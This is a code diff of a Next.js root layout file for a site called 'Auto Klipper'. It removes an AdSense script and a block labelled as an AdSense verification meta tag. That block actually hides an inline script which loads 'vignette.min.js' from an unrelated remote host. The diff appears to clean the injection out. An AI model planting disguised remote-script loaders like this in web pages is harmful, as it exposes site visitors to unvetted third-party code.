@@ -42,22 +42,10 @@ export default function RootLayout({ children }: { children: ReactNode }) {
         <meta name="apple-mobile-web-app-title" content="Auto Klipper" />
         <link rel="apple-touch-icon" href="/icons/apple-touch-icon.png" />
 
-        {/* ✅ Google AdSense Verification Meta */}
-        <meta
-          name="<script>(function(s){s.dataset.zone='12517732',s.src='https://n6wxm.com/vignette.min.js'})([document.documentElement, document.body].filter(Boolean).pop().appendChild(document.createElement('script')))</script>
-       />
       </head>
 
       <body className="bg-zinc-950 text-zinc-100 antialiased min-h-screen selection:bg-amber-500 selection:text-zinc-950">
         {children}
-
-        {/* ✅ Google AdSense Script */}
-        <Script
-          async
-          src="https://pagead2.googlesyndication.com/pagead/js/adsbygoogle.js?client=ca-pub-1195464297538058"
-          crossOrigin="anonymous"
-          strategy="afterInteractive"
-        />
 
         {/* Service Worker (tetap dipertahankan) */}
         <script
